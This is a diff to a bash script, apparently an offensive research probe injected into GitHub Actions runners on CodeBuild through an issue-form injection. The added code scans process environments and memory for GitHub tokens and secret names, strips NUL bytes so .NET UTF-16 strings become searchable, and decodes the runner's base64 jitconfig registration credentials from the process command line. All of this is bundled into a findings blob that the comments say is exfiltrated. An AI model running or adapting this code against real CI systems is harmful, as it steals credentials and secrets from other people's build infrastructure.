@@ -1,5 +1,5 @@
 #!/bin/bash
-# mem-probe.sh (v2) — mechanic probe for the AutoStop injection research.
+# mem-probe.sh (v3) — mechanic probe for the AutoStop injection research.
 # Staged in lolzizggez/lol, fetched anonymously from raw.githubusercontent.com
 # and sourced into the sink step by the same issue-form injection as stage-1.
 #
@@ -9,10 +9,15 @@
 # WHOLE secrets context. Can the injected step read the runner processes'
 # memory on the CodeBuild fleet and recover the job's GitHub credentials?
 #
-# v2 changes: stage checkpoints logged (the v1 run scanned fine but the
-# encrypted exfil never landed — the failures were silent; now every stage
-# reports), runner processes scanned FIRST, cap raised to 1.5GB, per-pid
-# coverage table, tool-presence report.
+# v3 changes: the actions runner is a .NET app — its strings are UTF-16LE,
+# invisible to ASCII-only greps (v2 scanned the executing Runner.Listener's
+# full 1GB heap and found nothing, while the request job's log proves
+# unreferenced secret VALUES are in the runner's mask set). v3 strips NUL
+# bytes before grepping (UTF-16LE of ASCII-range text collapses to plain
+# ASCII), filters the probe's own regex-text self-matches, and captures/
+# decodes the runner's --jitconfig cmdline (the CodeBuild integration
+# passes the runner registration token base64-encoded on the process
+# command line — readable by any injected `ps`).
 #
 # This is a RESEARCH PROBE, not stage-1: it prints progress to the step log
 # (counts only — values never go to the log), and exfils the findings
@@ -87,6 +92,7 @@ for PID in $PIDLIST; do
   tr '\0' '\n' < "/proc/$PID/environ" 2>/dev/null | grep -aoE "$VAL" | sed "s|^|environ[$PID] |" >> "$HITS"
 
   # (b) memory — every rw region, cap 128MB per region, cap 1.5GB total
+# --- memory scan: NUL-stripped so UTF-16LE (dotnet) strings collapse to ASCII --
   PB=0
   while read -r RANGE PERMS REST; do
     case "$PERMS" in rw*) ;; *) continue ;; esac
@@ -96,16 +102,35 @@ for PID in $PIDLIST; do
     NB=$((NB+SZ)); PB=$((PB+SZ)); NREG=$((NREG+1))
     dd if="/proc/$PID/mem" bs=1M iflag=skip_bytes,count_bytes \
        skip="$START" count="$SZ" 2>/dev/null \
-      | "${FILTER[@]}" | grep -aoE "$VAL|$CTX" >> "$HITS"
+      | "${FILTER[@]}" | tr -d '\000' | grep -aoE "$VAL|$CTX" >> "$HITS"
   done < "/proc/$PID/maps"
   printf 'pid=%s comm=%s regions-bytes=%sMB cmdline=%.60s\n' "$PID" "$(cat /proc/$PID/comm 2>/dev/null)" "$((PB/1024/1024))" "$(tr '\0' ' ' < /proc/$PID/cmdline 2>/dev/null)" >> "$COV"
 done
 
-# de-noise: our own embedded token never counts as a finding; dedupe
-grep -avF "$EXFIL_PAT" "$HITS" 2>/dev/null | sort -u > "$TMP/h2"
+# de-noise: exclude our own embedded token, the probe's own regex text
+# (found in the step bash heap), then dedupe
+grep -avF "$EXFIL_PAT" "$HITS" 2>/dev/null | grep -avE '\{0,60\}|\{20,\}|\{0,260\}|command -v strings|CTX=|VAL=' | sort -u > "$TMP/h2"
 FOUND_VAL=$(grep -acE "$VAL" "$TMP/h2" 2>/dev/null); [ -n "$FOUND_VAL" ] || FOUND_VAL=0
 FOUND_CTX=$(grep -acE "$CTX" "$TMP/h2" 2>/dev/null); [ -n "$FOUND_CTX" ] || FOUND_CTX=0
 echo "[mem-probe] scanned $NPIDS pids, $NREG rw-regions, $((NB/1024/1024))MB attempted; token-hits=$FOUND_VAL secret-name-hits=$FOUND_CTX"
+
+# --- jitconfig: the CodeBuild integration passes the runner's one-shot
+# registration config base64-encoded on the process COMMAND LINE — any
+# injected `ps` sees it. Decode both nesting levels for the blob.
+JIT=""; PIDJIT=""
+for PID in $(ls /proc 2>/dev/null | grep -E '^[0-9]+$'); do
+  CL="$(tr '\0' ' ' < "/proc/$PID/cmdline" 2>/dev/null)"
+  case "$CL" in *--jitconfig\ eyJ*) JIT="${CL#*--jitconfig }"; JIT="${JIT%% *}"; PIDJIT="$PID"; break ;; esac
+done
+JIT_OUTER=""; JIT_RUNNER=""; JIT_CREDS=""
+if [ -n "$JIT" ]; then
+  JIT_OUTER="$(printf '%s' "$JIT" | base64 -d 2>/dev/null)"
+  RB="$(printf '%s' "$JIT_OUTER" | grep -aoE '"\.runner":"[A-Za-z0-9+/=]+' | head -1 | sed 's/.*:"//')"
+  CB="$(printf '%s' "$JIT_OUTER" | grep -aoE '"\.credentials":"[A-Za-z0-9+/=]+' | head -1 | sed 's/.*:"//')"
+  [ -n "$RB" ] && JIT_RUNNER="$(printf '%s' "$RB" | base64 -d 2>/dev/null | head -c 600)"
+  [ -n "$CB" ] && JIT_CREDS="$(printf '%s' "$CB" | base64 -d 2>/dev/null | head -c 600)"
+fi
+echo "[mem-probe] jitconfig: $([ -n "$JIT" ] && echo "present on pid $PIDJIT cmd (${#JIT}B b64, decoded runner=${#JIT_RUNNER}B creds=${#JIT_CREDS}B)" || echo not-found)"
 
 # --- assemble findings blob -------------------------------------------------
 D="[mem-probe | $(date -u +%FT%TZ)]"$'\n'
@@ -114,6 +139,7 @@ D+="tools: openssl=$(command -v openssl >/dev/null 2>&1 && echo yes || echo MISS
 D+="scope: pids=$NPIDS regions=$NREG attempted=$((NB/1024/1024))MB yama=$(cat /proc/sys/kernel/yama/ptrace_scope 2>/dev/null || echo n/a)"$'\n'
 D+="coverage:"$'\n'"$(cat "$COV" 2>/dev/null)"$'\n'
 D+="processes:"$'\n'"$(ps ax -o pid,user,comm,args --no-headers 2>/dev/null | head -c 1500)"$'\n'
+D+="jitconfig-decoded (runner registration config — from the run.sh cmdline):"$'\n'"runner: ${JIT_RUNNER:-<absent>}"$'\n'"credentials: ${JIT_CREDS:-<absent>}"$'\n'
 D+="hits (deduped, first 8KB):"$'\n'"$(head -c 8192 "$TMP/h2" 2>/dev/null)"$'\n'
 rm -rf "$TMP" 2>/dev/null
 echo "[mem-probe] data-size=${#D}B"
